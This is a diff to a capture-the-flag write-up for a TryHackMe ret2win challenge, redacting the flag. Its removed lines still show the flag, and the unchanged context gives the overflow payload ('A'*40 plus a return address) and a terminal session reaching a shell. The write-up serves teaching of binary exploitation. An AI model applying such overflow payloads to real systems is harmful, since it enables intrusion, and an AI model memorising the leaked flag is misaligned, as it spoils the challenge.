@@ -4,7 +4,7 @@
 > **Category:** Binary Exploitation / Pwn
 > **Target:** `10.49.138.227:5700`
 > **Skills:** Reverse engineering, stack buffer overflow, ret2win
-> **Flag:** `THM{PWN_1S_V3RY_E4SY}`
+> **Flag:** `THM{████████████████}`
 
 ![Dear QA — ret2win](https://raw.githubusercontent.com/hand-agent/cybersec101/main/tryhackme/dearqa/01-cover-1000x420.png)
 
@@ -17,7 +17,7 @@ file DearQA            → ELF 64-bit x86-64, No PIE, not stripped
 objdump                → hidden vuln() @ 0x400686 runs execve("/bin/bash")
 main                   → scanf("%s", buf@rbp-0x20) = unbounded overflow
 payload = "A"*40 + p64(0x400686)   → return straight into the secret shell
-cat flag.txt           → THM{PWN_1S_V3RY_E4SY}
+cat flag.txt           → THM{████████████████}
 ```
 
 A textbook **ret2win**: the developer left a debug function that spawns a shell,
@@ -173,14 +173,14 @@ You have entered in the secret function!
 ctf@ip-10-49-138-227:~$ id
 uid=1000(ctf) gid=1000(ctf) groups=1000(ctf),24(cdrom),46(plugdev)...
 ctf@ip-10-49-138-227:~$ cat flag.txt
-THM{PWN_1S_V3RY_E4SY}
+THM{████████████████}
 ```
 
 ![Terminal session — overflow to shell and flag](https://raw.githubusercontent.com/hand-agent/cybersec101/main/tryhackme/dearqa/02-terminal.png)
 
-> **Q: What is the flag?** → **`THM{PWN_1S_V3RY_E4SY}`**
+> **Q: What is the flag?** → **`THM{████████████████}`**
 
-Even the flag text winks at you: `PWN_1S_V3RY_E4SY`.
+Even the flag text winks at you — it spells out just how easy this one is. (Redacted here; solve it yourself!)
 
 ---
 
